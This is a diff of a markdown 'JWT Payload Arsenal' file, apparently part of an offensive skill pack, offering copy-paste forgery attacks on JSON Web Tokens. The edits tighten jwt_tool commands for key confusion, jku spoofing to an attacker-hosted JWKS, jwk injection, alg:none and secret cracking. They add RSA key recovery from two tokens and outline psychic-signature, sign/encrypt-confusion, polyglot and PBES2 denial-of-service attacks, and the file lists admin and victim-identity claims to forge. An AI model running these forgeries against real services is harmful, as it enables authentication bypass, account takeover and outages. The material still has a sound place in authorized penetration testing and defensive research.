@@ -1,6 +1,6 @@
 # JWT Payload Arsenal — `godmode-jwt`
 
-Exhaustive, copy-paste JWT forgery/attack set. Authorized testing only. `SKILL.md` carries the curated subset and methodology; this file is the long tail. Pick by observed `alg`, header surface, and verifier behaviour. Every block notes when/why it works.
+Copy-paste JWT forgery/attack set. Authorized testing only. `SKILL.md` carries the curated subset and methodology; this file is the long tail. Pick by observed `alg`, header surface, and verifier behaviour. Every block notes when/why it works.
 
 Legend: `$JWT` = captured token; `public.pem` = target's RSA/EC public key; `oast` = your collaborator host. base64url everywhere (`-_` not `+/`; strip `=` padding).
 
@@ -62,12 +62,14 @@ Some libs reject empty sig but accept a garbage sig under `alg:none` — also tr
 #  - JWKS n,e -> PEM:
 python3 -c "import jwt,base64,json; ..."   # or use jwt_tool's jwks->pem, or:
 docker run --rm -it ticarpi/jwt_tool "$JWT" -V        # verify/derive
-#  - No JWKS? recover the key from TWO valid tokens:
-python3 jwt_tool.py -X k "$JWT1" "$JWT2"              # rsa_sign2n-style recovery
+#  - No JWKS? derive candidate RSA moduli from TWO valid RS* tokens (jwt_tool cannot do this):
+docker run --rm -it portswigger/sig2n "$JWT1" "$JWT2"   # PortSwigger wrapper of silentsignal/rsa_sign2n
+#    -> prints candidate n values, X.509 + PKCS1 keys (base64) and a test token per candidate;
+#       send each test token: the one the server accepts identifies the real key.
 
 # B. Sign a tampered token with the public key as the HMAC secret
-python3 jwt_tool.py "$JWT" -X k -pk public.pem        # auto key-confusion
-python3 jwt_tool.py "$JWT" -T -S hs256 -k public.pem  # tamper claims, then sign HS256 w/ public.pem
+python3 jwt_tool.py "$JWT" -X k -pk public.pem                       # key-confusion token
+python3 jwt_tool.py "$JWT" -X k -pk public.pem -I -pc role -pv admin  # same, with a tampered claim
 ```
 
 Burp **JWT Editor**: New Symmetric Key -> paste base64 of the EXACT public-key bytes -> change `alg` to HS256 -> edit claims -> Sign. Byte-exactness matters: try PEM with and without trailing `\n`, and DER. Also try HS384/HS512 if HS256 is rejected.
@@ -126,7 +128,7 @@ jku=https://oast/\.trusted.example.com/jwks.json         # backslash normalizati
 # or chain an in-scope open redirect / SSRF on the trusted host to reach your JWKS
 ```
 ```bash
-python3 jwt_tool.py "$JWT" -X s          # jku spoof (you still host the JWKS)
+python3 jwt_tool.py "$JWT" -X s -ju https://oast/jwks.json   # jku spoof (you host the JWKS it writes)
 ```
 
 ## 8. `jwk` / `x5c` self-signed key injection (header-embedded key trusted)
@@ -146,8 +148,19 @@ python3 jwt_tool.py "$JWT" -X i          # inject self-generated jwk into header
 # ES256/384/512 "psychic signature" (CVE-2022-21449, Java 15-18): signature (r=0,s=0)
 #   -> a zeroed ECDSA signature validates. Send r=0,s=0 (base64url of 64/96/132 zero bytes).
 # Null/empty sig on asymmetric verifiers: header.payload.  (empty) against RS*/ES* — broken libs skip the check.
-# JWE/JWS confusion: send a JWS where a JWE is expected (or vice-versa); "none"-encryption (alg:dir, enc:none).
-# Polyglot / sign-then-encrypt mix-ups (Tervoort BH USA 2023) in JOSE libraries handling both JWS and JWE.
+# jwt_tool: -X p emits the psychic-signature token; -X n a null signature; -X b a blank-password HMAC.
+# Tervoort, BH USA 2023 ("Three New Attacks Against JSON Web Tokens"):
+#  1. Sign/encrypt confusion: the app expects an RS*-signed JWS but the library also accepts JWE.
+#     Encrypt your own claims to the server's RSA PUBLIC key (RSA-OAEP + A128GCM etc.); the library
+#     decrypts with the private key and treats the result as authentic. Public key from JWKS or sig2n.
+#     Affected per the whitepaper: Authlib < 1.1.0, JWCrypto < 1.4, lestrrat-go/jwx < 0.12.0 (check each advisory).
+#  2. Polyglot token: python-jwt < 3.3.4 (CVE-2022-39227) parsed the compact form itself but let jwcrypto
+#     verify, which also accepts JSON serialization -> signed payload != payload the app reads.
+#     Shape: a JSON-serialized JWS carrying the original protected/payload/signature members, plus a
+#     member whose NAME is a compact-looking "<header>.<forged-payload>." string that the naive splitter reads.
+#  3. "Billion hashes" DoS: JWE PBES2 (alg PBES2-HS256+A128KW...) with header "p2c":2147483647 forces
+#     PBKDF2 to run that many iterations before the tag check fails. jose (npm) CVE-2022-36083, jose-jwt < 4.1.
+#     PROOF: one token with a modest p2c (e.g. 1e6) and a timing delta; never send the 2^31 value to prod.
 ```
 
 ## 10. Claim tampering targets (after you control the signature)
@@ -156,7 +169,7 @@ python3 jwt_tool.py "$JWT" -X i          # inject self-generated jwk into header
 # Privilege escalation
 "role":"admin"   "is_admin":true   "isAdmin":true   "admin":1   "scope":"admin"   "groups":["admins"]
 "permissions":["*"]   "authorities":["ROLE_ADMIN"]   "tier":"enterprise"   "plan":"pro"
-# Identity swap (IDOR-on-steroids)
+# Identity swap (cross-account access)
 "sub":"<victim-id>"   "user_id":1   "email":"victim@example.com"   "uid":"0"   "username":"admin"
 # Tenant / multi-tenancy
 "tenant":"other-org"   "org_id":"..."   "account":"..."
@@ -173,7 +186,7 @@ python3 jwt_tool.py "$JWT" -T                       # interactive tamper
 python3 jwt_tool.py "$JWT" -X a                     # alg:none variants
 python3 jwt_tool.py "$JWT" -X k -pk public.pem      # RS256->HS256 confusion
 python3 jwt_tool.py "$JWT" -X i                     # jwk injection
-python3 jwt_tool.py "$JWT" -X s                     # jku spoof
+python3 jwt_tool.py "$JWT" -X s -ju https://oast/jwks.json   # jku spoof
 python3 jwt_tool.py "$JWT" -C -d wordlist.txt       # crack HMAC secret
 python3 jwt_tool.py "$JWT" -S hs256 -p 'secret'     # sign with known secret
 python3 jwt_tool.py "$JWT" -S rs256 -pr priv.pem    # sign with your private key (jku/jwk)
